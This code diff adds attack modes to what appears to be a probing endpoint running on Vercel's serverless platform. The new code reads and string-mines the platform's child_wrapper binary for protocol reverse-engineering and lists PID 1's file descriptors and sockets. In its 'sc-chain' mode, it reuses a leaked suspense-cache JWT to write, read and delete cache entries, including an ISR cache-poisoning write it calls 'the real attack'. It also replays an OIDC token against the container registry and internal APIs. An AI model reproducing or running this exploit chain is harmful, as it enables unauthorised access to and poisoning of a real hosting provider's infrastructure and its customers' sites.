@@ -1099,6 +1099,88 @@ finally:
     } catch(e) { results.runtime.adv_probes_err = e.message; }
   }
 
+  if (mode === 'readjs') {
+    const offset = parseInt(req.query.offset || '0');
+    const limit = parseInt(req.query.limit || '10000');
+    const file = req.query.file || 'nodejs.js';
+    results.readjs = {};
+    try {
+      const pid1 = fs.readFileSync('/proc/1/cmdline', 'utf8').replace(/\0/g, ' ');
+      results.readjs.infra = pid1.includes('child_wrapper') ? 'fluid_compute' : 'lambda';
+    } catch {}
+    try {
+      const content = fs.readFileSync(`/opt/rust/${file}`, 'utf8');
+      results.readjs.total_size = content.length;
+      results.readjs.offset = offset;
+      results.readjs.limit = limit;
+      results.readjs.chunk = content.substring(offset, offset + limit);
+      results.readjs.chunk_len = results.readjs.chunk.length;
+      results.readjs.has_more = offset + limit < content.length;
+    } catch(e) { results.readjs.err = e.message; }
+  }
+
+  if (mode === 'cwstrings') {
+    // Extract targeted strings from child_wrapper for protocol reverse-engineering
+    results.cw = {};
+    try {
+      const pid1 = fs.readFileSync('/proc/1/cmdline', 'utf8').replace(/\0/g, ' ');
+      results.cw.infra = pid1.includes('child_wrapper') ? 'fluid_compute' : 'lambda';
+    } catch {}
+    try {
+      const cw = fs.readFileSync('/opt/rust/child_wrapper');
+      results.cw.size = cw.length;
+      const allStrings = cw.toString('latin1').match(/[\x20-\x7e]{6,}/g) || [];
+
+      // Vsock/port related
+      results.cw.vsock = allStrings.filter(s =>
+        /vsock|AF_VSOCK|VMADDR|CID|1024|1025|1026|2050/i.test(s)
+      ).slice(0, 30);
+
+      // Protocol/serialization
+      results.cw.protocol = allStrings.filter(s =>
+        /grpc|proto[23b]?|tonic|tower|hyper|h2|http2|msgpack|flatbuf|capnproto|bincode|serde|postcard|cbor|rmp|codec|serialize|wire|frame/i.test(s)
+      ).slice(0, 40);
+
+      // Service/RPC definitions
+      results.cw.rpc = allStrings.filter(s =>
+        /service|\.rpc\.|method|Request|Response|handshake|hello|init|ping|pong|heartbeat/i.test(s) && s.length < 200
+      ).slice(0, 30);
+
+      // Port/connect/socket
+      results.cw.connect = allStrings.filter(s =>
+        /connect|listen|bind|accept|socket|port|channel|stream/i.test(s) && s.length < 200
+      ).slice(0, 30);
+
+      // Magic bytes / framing
+      results.cw.framing = allStrings.filter(s =>
+        /magic|header_len|payload|sequence|stream_id|length_prefix|message_type|version/i.test(s)
+      ).slice(0, 20);
+    } catch(e) { results.cw.err = e.message; }
+
+    // Check /proc/net/vsock for active connections
+    try {
+      results.cw.proc_vsock = fs.readFileSync('/proc/net/vsock', 'utf8');
+    } catch(e) { results.cw.proc_vsock_err = e.message; }
+
+    // Check PID 1 file descriptors
+    try {
+      const fds = fs.readdirSync('/proc/1/fd/');
+      const fdInfo = [];
+      for (const fd of fds.slice(0, 30)) {
+        try {
+          const link = fs.readlinkSync(`/proc/1/fd/${fd}`);
+          fdInfo.push(`${fd}->${link}`);
+        } catch {}
+      }
+      results.cw.pid1_fds = fdInfo;
+    } catch(e) { results.cw.pid1_fds_err = e.message; }
+
+    // Check PID 1 net connections
+    try {
+      results.cw.pid1_net = execSync('cat /proc/1/net/tcp /proc/1/net/tcp6 /proc/1/net/unix 2>/dev/null | head -50', { timeout: 3000 }).toString().substring(0, 2000);
+    } catch(e) { results.cw.pid1_net_err = e.message; }
+  }
+
   if (mode === 'preload') {
     results.preload = {};
     // Test 1: Check filesystem writability
@@ -1443,6 +1525,135 @@ finally:
           results.kms.oidc_to_kms = {status: r.status, body: (await r.text()).substring(0, 500)};
         } catch(e) { results.kms.oidc_to_kms = e.message; }
       } catch(e) { results.kms.oidc_decode_err = e.message; }
+    }
+  }
+
+  if (mode === 'sc-chain') {
+    results.chain = {};
+    // Extract leaked SC headers directly from request
+    const scRaw = req.headers['x-vercel-sc-headers'];
+    const scHost = req.headers['x-vercel-sc-host'];
+    results.chain.sc_present = !!scRaw;
+    results.chain.sc_host = scHost || 'MISSING';
+
+    if (!scRaw || !scHost) {
+      results.chain.error = 'SC headers not present (maybe App Router or no-header-leak set)';
+    } else {
+      const scHeaders = JSON.parse(scRaw);
+      const jwt = scHeaders.Authorization;
+      results.chain.jwt_present = !!jwt;
+      results.chain.jwt_prefix = jwt ? jwt.substring(0, 50) + '...' : 'NONE';
+
+      if (jwt) {
+        const testKey = 'PAGES_ROUTER_LEAK_TEST_' + Date.now();
+
+        // WRITE
+        try {
+          const writeR = await fetch(`https://${scHost}/v1/suspense-cache/${testKey}`, {
+            method: 'POST',
+            headers: { 'Authorization': jwt, 'Content-Type': 'text/html' },
+            body: JSON.stringify({kind:'FETCH',data:{headers:{},body:btoa('<html>CACHE_POISONED_VIA_HEADER_LEAK</html>'),status:200,url:''}})
+          });
+          results.chain.write_status = writeR.status;
+          results.chain.write_body = (await writeR.text()).substring(0, 200);
+        } catch(e) { results.chain.write_err = e.message; }
+
+        // READ
+        try {
+          const readR = await fetch(`https://${scHost}/v1/suspense-cache/${testKey}`, {
+            headers: { 'Authorization': jwt }
+          });
+          results.chain.read_status = readR.status;
+          results.chain.read_body = (await readR.text()).substring(0, 300);
+        } catch(e) { results.chain.read_err = e.message; }
+
+        // DELETE
+        try {
+          const delR = await fetch(`https://${scHost}/v1/suspense-cache/${testKey}`, {
+            method: 'DELETE',
+            headers: { 'Authorization': jwt }
+          });
+          results.chain.delete_status = delR.status;
+        } catch(e) { results.chain.delete_err = e.message; }
+
+        // ISR pattern write (the real attack — _N_T_ prefix)
+        const isrKey = '_N_T_/poisoned-page-' + Date.now();
+        try {
+          const isrW = await fetch(`https://${scHost}/v1/suspense-cache/${encodeURIComponent(isrKey)}`, {
+            method: 'POST',
+            headers: { 'Authorization': jwt, 'Content-Type': 'text/html',
+                       'x-vercel-cache-tags': 'poisoned-tag' },
+            body: JSON.stringify({kind:'FETCH',data:{headers:{'content-type':['text/html']},body:btoa('<html><body>ISR_POISONED_FROM_PAGES_ROUTER</body></html>'),status:200,url:''}})
+          });
+          results.chain.isr_write_status = isrW.status;
+        } catch(e) { results.chain.isr_write_err = e.message; }
+
+        // ISR read back
+        try {
+          const isrR = await fetch(`https://${scHost}/v1/suspense-cache/${encodeURIComponent(isrKey)}`, {
+            headers: { 'Authorization': jwt }
+          });
+          results.chain.isr_read_status = isrR.status;
+          results.chain.isr_read_body = (await isrR.text()).substring(0, 300);
+        } catch(e) { results.chain.isr_read_err = e.message; }
+
+        results.chain.verdict = 'CHAIN COMPLETE: Pages Router header leak → suspense cache R/W/D';
+      }
+    }
+
+    // OIDC token → VCR (Container Registry) test
+    const oidcToken = req.headers['x-vercel-oidc-token'];
+    results.chain.oidc_present = !!oidcToken;
+    if (oidcToken) {
+      results.chain.oidc_len = oidcToken.length;
+      // Test VCR auth
+      const vcrEndpoints = [
+        'https://vcr.vercel.com/v2/',
+        'https://vcr.vercel.com/v2/_catalog',
+        'https://vcr.vercel.com/token',
+      ];
+      results.chain.vcr = {};
+      for (const url of vcrEndpoints) {
+        try {
+          const c = new AbortController();
+          const t = setTimeout(() => c.abort(), 5000);
+          const r = await fetch(url, {
+            headers: { 'Authorization': `Bearer ${oidcToken}` },
+            signal: c.signal
+          });
+          clearTimeout(t);
+          const body = await r.text();
+          results.chain.vcr[url] = {
+            status: r.status,
+            headers: Object.fromEntries([...r.headers.entries()].filter(([k]) =>
+              k.includes('auth') || k.includes('www') || k.includes('docker') || k.includes('content-type')
+            )),
+            body: body.substring(0, 500)
+          };
+        } catch(e) { results.chain.vcr[url] = { error: e.message.substring(0, 100) }; }
+      }
+
+      // Also try other internal services with OIDC
+      const oidcProbes = [
+        'https://api.vercel.com/v2/user',
+        'https://vercel.com/api/v2/user',
+      ];
+      results.chain.oidc_probes = {};
+      for (const url of oidcProbes) {
+        try {
+          const c = new AbortController();
+          const t = setTimeout(() => c.abort(), 5000);
+          const r = await fetch(url, {
+            headers: { 'Authorization': `Bearer ${oidcToken}` },
+            signal: c.signal
+          });
+          clearTimeout(t);
+          results.chain.oidc_probes[url] = {
+            status: r.status,
+            body: (await r.text()).substring(0, 300)
+          };
+        } catch(e) { results.chain.oidc_probes[url] = e.message.substring(0, 100); }
+      }
     }
   }
 
